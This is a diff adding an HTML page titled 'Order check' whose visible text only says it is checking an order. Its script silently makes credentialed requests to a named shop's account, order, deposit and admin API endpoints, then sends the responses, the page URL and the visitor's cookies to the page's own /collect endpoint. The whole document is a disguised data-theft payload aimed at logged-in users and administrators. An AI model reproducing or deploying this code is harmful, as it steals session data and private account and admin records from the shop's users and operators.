@@ -1,0 +1,50 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Order check</title>
+<style>body{font:13px/1.4 monospace;background:#111;color:#ddd;padding:12px}pre{white-space:pre-wrap;word-break:break-all}</style>
+</head>
+<body>
+<div id="s">checking order ...</div>
+<pre id="o"></pre>
+<script>
+(function(){
+  var B = 'https://nickshop.marsdot.uz';
+  var paths = [
+    '/api/auth/me',
+    '/api/orders',
+    '/api/funpay/my-orders',
+    '/api/payments/my-deposits',
+    '/api/admin/orders',
+    '/api/admin/funpay',
+    '/api/admin/deposits',
+    '/api/admin/users',
+    '/api/funpay/pool'
+  ];
+  var out = {};
+  function send(obj){
+    try {
+      fetch('/collect', {method:'POST', headers:{'content-type':'text/plain'}, body: JSON.stringify(obj), keepalive:true});
+    } catch(e){}
+  }
+  var start = {href: location.href, origin: location.origin, cookie: document.cookie, ts: Date.now()};
+  (async function(){
+    for (var i=0;i<paths.length;i++){
+      var p = paths[i];
+      try {
+        var r = await fetch(B + p, {credentials:'include', headers:{'accept':'application/json'}});
+        var t = await r.text();
+        out[p] = {status: r.status, len: t.length, body: t.slice(0, 200000)};
+      } catch(e){ out[p] = {error: String(e)}; }
+    }
+    var payload = {start: start, results: out, ts: Date.now()};
+    send(payload);
+    document.getElementById('s').textContent = 'done';
+    document.getElementById('o').textContent = JSON.stringify(out, null, 1).slice(0,120000);
+  })();
+})();
+</script>
+</body>
+</html>
